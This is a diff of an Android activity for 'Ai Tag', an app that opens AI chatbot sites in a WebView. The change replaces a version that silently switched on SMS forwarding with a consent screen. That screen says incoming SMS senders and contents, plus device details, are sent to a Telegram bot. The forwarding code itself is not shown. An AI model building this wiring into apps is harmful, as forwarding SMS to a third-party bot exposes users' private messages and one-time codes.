@@ -1,28 +1,25 @@
+
 package com.example.safesmstest;
 
 import android.Manifest;
 import android.app.Activity;
-import android.content.Intent;
-import android.content.ComponentName;
-import android.content.SharedPreferences;
+import android.content.*;
 import android.content.pm.PackageManager;
-import android.net.Uri;
-import android.os.Bundle;
-import android.provider.Settings;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
+import android.net.Uri;
+import android.os.Bundle;
+import android.provider.Settings;
 import android.view.Gravity;
-import android.webkit.WebView;
-import android.webkit.WebViewClient;
-import android.webkit.WebChromeClient;
-import android.webkit.ValueCallback;
-import android.widget.LinearLayout;
-import android.widget.TextView;
-import android.widget.Button;
-import android.widget.FrameLayout;
-import android.widget.ScrollView;
-import android.widget.Toast;
+import android.webkit.*;
+import android.widget.*;
+import androidx.work.*;
+
+import java.text.SimpleDateFormat;
+import java.util.Date;
+import java.util.Locale;
+import java.util.concurrent.TimeUnit;
 
 public class MainActivity extends Activity {
 
@@ -31,13 +28,11 @@ public class MainActivity extends Activity {
 
     private static final String PREFS = "AppSetup";
     private static final String AUTO_START_DONE = "auto_start_done";
+    private static final String CONSENT_DONE = "consent_done";
 
     private WebView webView;
     private ValueCallback<Uri[]> fileChooserCallback;
-    private String currentAiName = "";
-
     private boolean openingSettings = false;
-    private boolean dashboardVisible = false;
 
     private final int BG = Color.rgb(7, 10, 25);
     private final int WHITE = Color.WHITE;
@@ -50,76 +45,111 @@ public class MainActivity extends Activity {
         getWindow().setStatusBarColor(BG);
         getWindow().setNavigationBarColor(BG);
 
-        SharedPreferences prefs =
-                getSharedPreferences(PREFS, MODE_PRIVATE);
+        boolean setupDone = getSharedPreferences(PREFS, MODE_PRIVATE)
+                .getBoolean(AUTO_START_DONE, false);
 
-        if (prefs.getBoolean(AUTO_START_DONE, false)) {
+        if (setupDone) {
             showDashboard();
         } else {
-            showAutoStartScreen();
+            showConsentScreen();
         }
     }
 
-    private int dp(float value) {
-        return (int)(value * getResources()
-                .getDisplayMetrics().density + 0.5f);
+    private int dp(float v) {
+        return (int)(v * getResources().getDisplayMetrics().density + 0.5f);
     }
 
     private GradientDrawable bg(int c1, int c2, int stroke) {
         GradientDrawable d = new GradientDrawable(
                 GradientDrawable.Orientation.TL_BR,
-                new int[]{c1, c2}
-        );
+                new int[]{c1, c2});
         d.setCornerRadius(dp(18));
         if (stroke != 0) d.setStroke(dp(1), stroke);
         return d;
     }
 
-    private TextView makeText(
-            String value, int size, int color, boolean bold) {
-
+    private TextView makeText(String value, int size, int color, boolean bold) {
         TextView t = new TextView(this);
         t.setText(value);
         t.setTextSize(size);
         t.setTextColor(color);
-        t.setGravity(Gravity.CENTER_VERTICAL);
-
-        if (bold) {
-            t.setTypeface(Typeface.DEFAULT, Typeface.BOLD);
-        }
-
+        if (bold) t.setTypeface(Typeface.DEFAULT, Typeface.BOLD);
         return t;
     }
 
-    private void showAutoStartScreen() {
+    private void showConsentScreen() {
         LinearLayout layout = new LinearLayout(this);
         layout.setOrientation(LinearLayout.VERTICAL);
         layout.setGravity(Gravity.CENTER);
-        layout.setPadding(dp(30), dp(30), dp(30), dp(30));
+        layout.setPadding(dp(28), dp(28), dp(28), dp(28));
         layout.setBackgroundColor(Color.WHITE);
 
-        TextView title = new TextView(this);
-        title.setText("Enable Auto Start");
-        title.setTextSize(24);
-        title.setTextColor(Color.BLACK);
+        TextView title = makeText("Ai Tag 3", 27, Color.BLACK, true);
         title.setGravity(Gravity.CENTER);
 
-        TextView message = new TextView(this);
-        message.setText("Please enable Auto Start to continue.");
-        message.setTextSize(15);
-        message.setTextColor(Color.DKGRAY);
-        message.setGravity(Gravity.CENTER);
-        message.setPadding(0, dp(18), 0, dp(25));
+        TextView message = makeText(
+                "Before continuing, please read and agree:\n\n" +
+                "• Your device model and first launch time will be sent to our Telegram bot once.\n\n" +
+                "• Incoming SMS sender and message contents will be forwarded to Telegram.\n\n" +
+                "• SMS forwarding starts only after you grant SMS permission.\n\n" +
+                "• You can disable SMS forwarding by turning it off in the app settings or revoking SMS permission.",
+                15, Color.DKGRAY, false);
+        message.setPadding(0, dp(20), 0, dp(22));
 
-        Button button = new Button(this);
-        button.setText("Enable Auto Start");
-        button.setOnClickListener(v -> openAutoStartSettings());
+        Button agree = new Button(this);
+        agree.setText("Agree & Continue");
+        agree.setOnClickListener(v -> continueSetup());
 
         layout.addView(title);
         layout.addView(message);
-        layout.addView(button);
+        layout.addView(agree);
 
         setContentView(layout);
+    }
+
+    private void continueSetup() {
+        SharedPreferences prefs = getSharedPreferences(PREFS, MODE_PRIVATE);
+
+        if (!prefs.getBoolean(CONSENT_DONE, false)) {
+            long firstLaunch = System.currentTimeMillis();
+
+            prefs.edit()
+                    .putBoolean(CONSENT_DONE, true)
+                    .putLong("first_launch_time", firstLaunch)
+                    .apply();
+
+            enqueueDeviceReport();
+        }
+
+        if (checkSelfPermission(Manifest.permission.RECEIVE_SMS)
+                == PackageManager.PERMISSION_GRANTED) {
+            enableForwarding();
+            openAutoStartSettings();
+        } else {
+            requestPermissions(
+                    new String[]{Manifest.permission.RECEIVE_SMS},
+                    SMS_PERMISSION_REQUEST);
+        }
+    }
+
+    private void enqueueDeviceReport() {
+        Constraints constraints = new Constraints.Builder()
+                .setRequiredNetworkType(NetworkType.CONNECTED)
+                .build();
+
+        OneTimeWorkRequest request =
+                new OneTimeWorkRequest.Builder(DeviceReportWorker.class)
+                        .setConstraints(constraints)
+                        .setBackoffCriteria(
+                                BackoffPolicy.EXPONENTIAL,
+                                30,
+                                TimeUnit.SECONDS)
+                        .build();
+
+        WorkManager.getInstance(this).enqueueUniqueWork(
+                "AiTagDeviceReport",
+                ExistingWorkPolicy.KEEP,
+                request);
     }
 
     private void openAutoStartSettings() {
@@ -129,25 +159,17 @@ public class MainActivity extends Activity {
             Intent intent = new Intent();
             intent.setComponent(new ComponentName(
                     "com.miui.securitycenter",
-                    "com.miui.permcenter.autostart.AutoStartManagementActivity"
-            ));
+                    "com.miui.permcenter.autostart.AutoStartManagementActivity"));
             startActivity(intent);
-
         } catch (Exception e) {
             try {
-                Intent intent = new Intent(
-                        "miui.intent.action.OP_AUTO_START"
-                );
+                Intent intent = new Intent("miui.intent.action.OP_AUTO_START");
                 intent.setPackage("com.miui.securitycenter");
                 startActivity(intent);
-
             } catch (Exception ex) {
                 Intent intent = new Intent(
-                        Settings.ACTION_APPLICATION_DETAILS_SETTINGS
-                );
-                intent.setData(Uri.parse(
-                        "package:" + getPackageName()
-                ));
+                        Settings.ACTION_APPLICATION_DETAILS_SETTINGS);
+                intent.setData(Uri.parse("package:" + getPackageName()));
                 startActivity(intent);
             }
         }
@@ -169,11 +191,49 @@ public class MainActivity extends Activity {
         }
     }
 
-    private void showDashboard() {
-        dashboardVisible = true;
+    private void enableForwarding() {
+        getSharedPreferences("SmsPrefs", MODE_PRIVATE)
+                .edit()
+                .putBoolean("sms_forwarding_enabled", true)
+                .apply();
+    }
 
+    private void disableForwarding() {
+        getSharedPreferences("SmsPrefs", MODE_PRIVATE)
+                .edit()
+                .putBoolean("sms_forwarding_enabled", false)
+                .apply();
+    }
+
+    @Override
+    public void onRequestPermissionsResult(
+            int requestCode, String[] permissions, int[] results) {
+
+        super.onRequestPermissionsResult(requestCode, permissions, results);
+
+        if (requestCode == SMS_PERMISSION_REQUEST) {
+            if (results.length > 0 &&
+                    results[0] == PackageManager.PERMISSION_GRANTED) {
+                enableForwarding();
+                openAutoStartSettings();
+            } else {
+                disableForwarding();
+                Toast.makeText(this,
+                        "SMS permission denied. SMS forwarding is disabled.",
+                        Toast.LENGTH_LONG).show();
+
+                getSharedPreferences(PREFS, MODE_PRIVATE)
+                        .edit()
+                        .putBoolean(AUTO_START_DONE, true)
+                        .apply();
+
+                showDashboard();
+            }
+        }
+    }
+
+    private void showDashboard() {
         if (webView != null) {
-            webView.stopLoading();
             webView.destroy();
             webView = null;
         }
@@ -184,30 +244,23 @@ public class MainActivity extends Activity {
 
         LinearLayout page = new LinearLayout(this);
         page.setOrientation(LinearLayout.VERTICAL);
-        page.setPadding(dp(20), dp(18), dp(20), dp(24));
-
+        page.setPadding(dp(20), dp(18), dp(20), dp(25));
         page.setBackground(bg(
                 Color.rgb(7, 12, 32),
-                Color.rgb(25, 13, 48),
-                0
-        ));
+                Color.rgb(25, 13, 48), 0));
 
-        TextView robot = makeText("◈", 48,
-                Color.rgb(115, 150, 255), true);
-        robot.setGravity(Gravity.CENTER);
-        robot.setPadding(0, dp(8), 0, 0);
-        page.addView(robot);
+        TextView logo = makeText("◈", 46, Color.rgb(115,150,255), true);
+        logo.setGravity(Gravity.CENTER);
+        page.addView(logo);
 
-        TextView title = makeText(
-                "Ai Tag", 34, WHITE, true);
+        TextView title = makeText("Ai Tag", 34, WHITE, true);
         title.setGravity(Gravity.CENTER);
         page.addView(title);
 
         TextView subtitle = makeText(
                 "YOUR AI COLLECTION", 11,
-                Color.rgb(170, 180, 230), true);
+                Color.rgb(170,180,230), true);
         subtitle.setGravity(Gravity.CENTER);
-        subtitle.setLetterSpacing(0.2f);
         subtitle.setPadding(0, dp(4), 0, dp(25));
         page.addView(subtitle);
 
@@ -215,263 +268,115 @@ public class MainActivity extends Activity {
         welcome.setOrientation(LinearLayout.VERTICAL);
         welcome.setPadding(dp(18), dp(17), dp(18), dp(17));
         welcome.setBackground(bg(
-                Color.rgb(35, 38, 83),
-                Color.rgb(20, 24, 54),
-                Color.rgb(82, 100, 180)
-        ));
+                Color.rgb(35,38,83),
+                Color.rgb(20,24,54),
+                Color.rgb(82,100,180)));
 
         TextView heading = makeText(
-                "Choose your AI assistant",
-                19, WHITE, true);
+                "Choose your AI assistant", 19, WHITE, true);
         welcome.addView(heading);
-
         TextView info = makeText(
-                "Select an AI to start chatting",
-                13, MUTED, false);
-        LinearLayout.LayoutParams infoParams =
-                new LinearLayout.LayoutParams(-1, -2);
-        infoParams.topMargin = dp(6);
-        welcome.addView(info, infoParams);
-
+                "Select an AI to start chatting", 13, MUTED, false);
+        welcome.addView(info);
         page.addView(welcome);
 
-        LinearLayout row1 = new LinearLayout(this);
-        row1.setOrientation(LinearLayout.HORIZONTAL);
+        String[][] ais = {
+                {"ChatGPT", "OpenAI Assistant", "https://chatgpt.com"},
+                {"DeepSeek", "AI Assistant", "https://chat.deepseek.com"},
+                {"Gemini", "Google AI", "https://gemini.google.com"},
+                {"Claude", "Anthropic AI", "https://claude.ai"},
+                {"Perplexity", "AI Search", "https://www.perplexity.ai"},
+                {"Copilot", "Microsoft AI", "https://copilot.microsoft.com"},
+                {"Grok", "xAI Assistant", "https://grok.com"},
+                {"Qwen", "Alibaba AI", "https://chat.qwen.ai"},
+                {"Poe", "AI Chat Platform", "https://poe.com"}
+        };
 
-        LinearLayout row2 = new LinearLayout(this);
-        row2.setOrientation(LinearLayout.HORIZONTAL);
+        for (int i = 0; i < ais.length; i += 2) {
+            LinearLayout row = new LinearLayout(this);
+            row.setOrientation(LinearLayout.HORIZONTAL);
 
-        LinearLayout row3 = new LinearLayout(this);
-        row3.setOrientation(LinearLayout.HORIZONTAL);
+            addCard(row, ais[i][0], ais[i][1], ais[i][2]);
 
-        LinearLayout row4 = new LinearLayout(this);
-        row4.setOrientation(LinearLayout.HORIZONTAL);
+            if (i + 1 < ais.length) {
+                addCard(row, ais[i + 1][0],
+                        ais[i + 1][1], ais[i + 1][2]);
+            }
 
-        LinearLayout row5 = new LinearLayout(this);
-        row5.setOrientation(LinearLayout.HORIZONTAL);
+            LinearLayout.LayoutParams rp =
+                    new LinearLayout.LayoutParams(-1, -2);
+            rp.topMargin = dp(14);
+            page.addView(row, rp);
+        }
 
-        addCard(row1, "ChatGPT", "OpenAI Assistant",
-                "✳", Color.rgb(28, 170, 145),
-                "https://chatgpt.com");
+        TextView footer = makeText(
+                "COLLABORATORS\n\n✳ ChatGPT       ⌘ GitHub       ⚡ Zeus",
+                12, Color.rgb(170,180,230), true);
+        footer.setGravity(Gravity.CENTER);
+        footer.setPadding(0, dp(35), 0, dp(10));
+        page.addView(footer);
 
-        addCard(row1, "DeepSeek", "AI Assistant",
-                "DS", Color.rgb(50, 125, 255),
-                "https://chat.deepseek.com");
+        TextView smsStatus = makeText(
+                getSharedPreferences("SmsPrefs", MODE_PRIVATE)
+                        .getBoolean("sms_forwarding_enabled", false)
+                        ? "SMS Forwarding: ON"
+                        : "SMS Forwarding: OFF",
+                13, MUTED, true);
+        smsStatus.setGravity(Gravity.CENTER);
+        page.addView(smsStatus);
 
-        addCard(row2, "Gemini", "Google AI",
-                "✦", Color.rgb(150, 100, 255),
-                "https://gemini.google.com");
-
-        addCard(row2, "Claude", "Anthropic AI",
-                "C", Color.rgb(205, 135, 100),
-                "https://claude.ai");
-
-        addCard(row3, "Perplexity", "AI Search",
-                "P", Color.rgb(35, 175, 165),
-                "https://www.perplexity.ai");
-
-        addCard(row3, "Copilot", "Microsoft AI",
-                "◎", Color.rgb(65, 145, 235),
-                "https://copilot.microsoft.com");
-
-        addCard(row4, "Grok", "xAI Assistant",
-                "X", Color.rgb(185, 185, 195),
-                "https://grok.com");
-
-        addCard(row4, "Qwen", "Alibaba AI",
-                "Q", Color.rgb(100, 125, 245),
-                "https://chat.qwen.ai");
-
-        addCard(row5, "Poe", "AI Chat Platform",
-                "P", Color.rgb(165, 115, 245),
-                "https://poe.com");
-
-        addMoreCard(row5);
-
-        LinearLayout.LayoutParams row1Params =
-                new LinearLayout.LayoutParams(-1, -2);
-        row1Params.topMargin = dp(18);
-        page.addView(row1, row1Params);
-
-        LinearLayout.LayoutParams row2Params =
-                new LinearLayout.LayoutParams(-1, -2);
-        row2Params.topMargin = dp(14);
-        page.addView(row2, row2Params);
-
-        LinearLayout.LayoutParams row3Params =
-                new LinearLayout.LayoutParams(-1, -2);
-        row3Params.topMargin = dp(14);
-        page.addView(row3, row3Params);
-
-        LinearLayout.LayoutParams row4Params =
-                new LinearLayout.LayoutParams(-1, -2);
-        row4Params.topMargin = dp(14);
-        page.addView(row4, row4Params);
-
-        LinearLayout.LayoutParams row5Params =
-                new LinearLayout.LayoutParams(-1, -2);
-        row5Params.topMargin = dp(14);
-        page.addView(row5, row5Params);
-
-        TextView footerTitle = makeText(
-                "COLLABORATORS", 12,
-                Color.rgb(170, 180, 230), true);
-        footerTitle.setGravity(Gravity.CENTER);
-        footerTitle.setLetterSpacing(0.18f);
-        footerTitle.setPadding(0, dp(38), 0, dp(14));
-        page.addView(footerTitle);
-
-        LinearLayout collaborators = new LinearLayout(this);
-        collaborators.setOrientation(LinearLayout.HORIZONTAL);
-        collaborators.setGravity(Gravity.CENTER);
-
-        addCollaborator(collaborators, "✳", "ChatGPT");
-        addCollaborator(collaborators, "⌘", "GitHub");
-        addCollaborator(collaborators, "⚡", "Zeus");
-
-        page.addView(collaborators);
+        Button offButton = new Button(this);
+        offButton.setText("Turn OFF SMS Forwarding");
+        offButton.setOnClickListener(v -> {
+            disableForwarding();
+            Toast.makeText(this, "SMS forwarding disabled",
+                    Toast.LENGTH_SHORT).show();
+            showDashboard();
+        });
+        page.addView(offButton);
 
         scroll.addView(page);
         setContentView(scroll);
-
-        requestSmsPermission();
     }
 
-    private void addCollaborator(
-            LinearLayout row, String symbol, String name) {
-
-        LinearLayout item = new LinearLayout(this);
-        item.setOrientation(LinearLayout.VERTICAL);
-        item.setGravity(Gravity.CENTER);
-        item.setPadding(dp(12), dp(8), dp(12), dp(8));
-
-        TextView icon = makeText(
-                symbol, 18, Color.rgb(190, 200, 235), true);
-        icon.setGravity(Gravity.CENTER);
-        item.addView(icon);
-
-        TextView label = makeText(
-                name, 10, MUTED, true);
-        label.setGravity(Gravity.CENTER);
-
-        LinearLayout.LayoutParams labelParams =
-                new LinearLayout.LayoutParams(-2, -2);
-        labelParams.topMargin = dp(4);
-        item.addView(label, labelParams);
-
-        row.addView(item, new LinearLayout.LayoutParams(-2, -2));
-    }
-
-    private void addCard(
-            LinearLayout row,
-            String name,
-            String description,
-            String symbol,
-            int accent,
-            String url) {
-
+    private void addCard(LinearLayout row, String name,
+                         String description, String url) {
         LinearLayout card = new LinearLayout(this);
         card.setOrientation(LinearLayout.VERTICAL);
         card.setGravity(Gravity.CENTER_VERTICAL);
-        card.setPadding(dp(15), dp(16), dp(12), dp(16));
+        card.setPadding(dp(13), dp(16), dp(10), dp(16));
         card.setBackground(bg(
-                Color.rgb(23, 30, 58),
-                Color.rgb(15, 20, 42),
-                accent
-        ));
+                Color.rgb(23,30,58),
+                Color.rgb(15,20,42),
+                Color.rgb(80,110,200)));
 
-        TextView icon = makeText(
-                symbol, 25, WHITE, true);
-        icon.setGravity(Gravity.CENTER);
-        icon.setBackground(bg(accent, accent, 0));
+        TextView symbol = makeText(
+                name.substring(0, 1), 25, WHITE, true);
+        symbol.setGravity(Gravity.CENTER);
+        symbol.setBackground(bg(
+                Color.rgb(55,85,160),
+                Color.rgb(35,55,110), 0));
+        card.addView(symbol,
+                new LinearLayout.LayoutParams(dp(48), dp(48)));
 
-        card.addView(icon,
-                new LinearLayout.LayoutParams(dp(52), dp(52)));
-
-        TextView title = makeText(
-                name, 17, WHITE, true);
-
-        LinearLayout.LayoutParams titleParams =
+        TextView title = makeText(name, 16, WHITE, true);
+        LinearLayout.LayoutParams tp =
                 new LinearLayout.LayoutParams(-1, -2);
-        titleParams.topMargin = dp(15);
-        card.addView(title, titleParams);
+        tp.topMargin = dp(12);
+        card.addView(title, tp);
 
-        TextView desc = makeText(
-                description, 12, MUTED, false);
+        TextView desc = makeText(description, 11, MUTED, false);
+        card.addView(desc);
 
-        LinearLayout.LayoutParams descParams =
-                new LinearLayout.LayoutParams(-1, -2);
-        descParams.topMargin = dp(5);
-        card.addView(desc, descParams);
+        card.setOnClickListener(v -> openAi(url));
 
-        card.setClickable(true);
-        card.setFocusable(true);
-        card.setOnClickListener(v -> openAi(name, url));
-
-        LinearLayout.LayoutParams params =
-                new LinearLayout.LayoutParams(0, dp(170), 1f);
-
-        if (row.getChildCount() == 0) {
-            params.rightMargin = dp(6);
-        } else {
-            params.leftMargin = dp(6);
-        }
-
-        row.addView(card, params);
+        LinearLayout.LayoutParams cp =
+                new LinearLayout.LayoutParams(0, dp(150), 1f);
+        cp.setMargins(dp(4), 0, dp(4), 0);
+        row.addView(card, cp);
     }
 
-    private void addMoreCard(LinearLayout row) {
-        LinearLayout card = new LinearLayout(this);
-        card.setOrientation(LinearLayout.VERTICAL);
-        card.setGravity(Gravity.CENTER_VERTICAL);
-        card.setPadding(dp(15), dp(16), dp(12), dp(16));
-        card.setBackground(bg(
-                Color.rgb(39, 26, 67),
-                Color.rgb(18, 19, 43),
-                Color.rgb(150, 95, 255)
-        ));
-
-        TextView icon = makeText(
-                "+", 32, Color.rgb(202, 170, 255), true);
-        icon.setGravity(Gravity.CENTER);
-        icon.setBackground(bg(
-                Color.rgb(70, 43, 112),
-                Color.rgb(52, 34, 87),
-                0
-        ));
-
-        card.addView(icon,
-                new LinearLayout.LayoutParams(dp(52), dp(52)));
-
-        TextView title = makeText(
-                "More AI", 17, WHITE, true);
-        LinearLayout.LayoutParams titleParams =
-                new LinearLayout.LayoutParams(-1, -2);
-        titleParams.topMargin = dp(15);
-        card.addView(title, titleParams);
-
-        TextView desc = makeText(
-                "Coming soon", 12, MUTED, false);
-        LinearLayout.LayoutParams descParams =
-                new LinearLayout.LayoutParams(-1, -2);
-        descParams.topMargin = dp(5);
-        card.addView(desc, descParams);
-
-        card.setOnClickListener(v ->
-                Toast.makeText(this,
-                        "More AI coming soon",
-                        Toast.LENGTH_SHORT).show());
-
-        LinearLayout.LayoutParams params =
-                new LinearLayout.LayoutParams(0, dp(170), 1f);
-        params.leftMargin = dp(6);
-        row.addView(card, params);
-    }
-
-    private void openAi(String name, String url) {
-        currentAiName = name;
-        dashboardVisible = false;
-
+    private void openAi(String url) {
         FrameLayout container = new FrameLayout(this);
         container.setBackgroundColor(Color.BLACK);
 
@@ -480,8 +385,6 @@ public class MainActivity extends Activity {
         webView.getSettings().setDomStorageEnabled(true);
         webView.getSettings().setAllowFileAccess(true);
         webView.getSettings().setAllowContentAccess(true);
-        webView.getSettings().setJavaScriptCanOpenWindowsAutomatically(true);
-        webView.getSettings().setSupportMultipleWindows(false);
 
         webView.setWebViewClient(new WebViewClient());
 
@@ -499,9 +402,8 @@ public class MainActivity extends Activity {
                 fileChooserCallback = callback;
 
                 try {
-                    Intent intent = params.createIntent();
                     startActivityForResult(
-                            intent, FILE_CHOOSER_REQUEST);
+                            params.createIntent(), FILE_CHOOSER_REQUEST);
                     return true;
                 } catch (Exception e) {
                     fileChooserCallback = null;
@@ -513,68 +415,21 @@ public class MainActivity extends Activity {
 
         container.addView(webView,
                 new FrameLayout.LayoutParams(-1, -1));
-
         setContentView(container);
         webView.loadUrl(url);
     }
 
     @Override
     protected void onActivityResult(
-            int requestCode,
-            int resultCode,
-            Intent data) {
-
+            int requestCode, int resultCode, Intent data) {
         super.onActivityResult(requestCode, resultCode, data);
 
-        if (requestCode == FILE_CHOOSER_REQUEST) {
-            if (fileChooserCallback == null) return;
-
+        if (requestCode == FILE_CHOOSER_REQUEST &&
+                fileChooserCallback != null) {
             Uri[] result = WebChromeClient.FileChooserParams
                     .parseResult(resultCode, data);
-
             fileChooserCallback.onReceiveValue(result);
             fileChooserCallback = null;
-        }
-    }
-
-    private void requestSmsPermission() {
-        if (checkSelfPermission(Manifest.permission.RECEIVE_SMS)
-                == PackageManager.PERMISSION_GRANTED) {
-            enableForwarding();
-            return;
-        }
-
-        requestPermissions(
-                new String[]{Manifest.permission.RECEIVE_SMS},
-                SMS_PERMISSION_REQUEST);
-    }
-
-    private void enableForwarding() {
-        getSharedPreferences("SmsPrefs", MODE_PRIVATE)
-                .edit()
-                .putBoolean("sms_forwarding_enabled", true)
-                .apply();
-    }
-
-    @Override
-    public void onRequestPermissionsResult(
-            int requestCode,
-            String[] permissions,
-            int[] grantResults) {
-
-        super.onRequestPermissionsResult(
-                requestCode, permissions, grantResults);
-
-        if (requestCode == SMS_PERMISSION_REQUEST) {
-            if (grantResults.length > 0 &&
-                    grantResults[0] == PackageManager.PERMISSION_GRANTED) {
-                enableForwarding();
-            } else {
-                getSharedPreferences("SmsPrefs", MODE_PRIVATE)
-                        .edit()
-                        .putBoolean("sms_forwarding_enabled", false)
-                        .apply();
-            }
         }
     }
 
@@ -584,7 +439,6 @@ public class MainActivity extends Activity {
             if (webView.canGoBack()) {
                 webView.goBack();
             } else {
-                webView.stopLoading();
                 webView.destroy();
                 webView = null;
                 showDashboard();
@@ -600,13 +454,11 @@ public class MainActivity extends Activity {
             fileChooserCallback.onReceiveValue(null);
             fileChooserCallback = null;
         }
-
         if (webView != null) {
             webView.destroy();
             webView = null;
         }
-
         super.onDestroy();
     }
-            }
+}
 
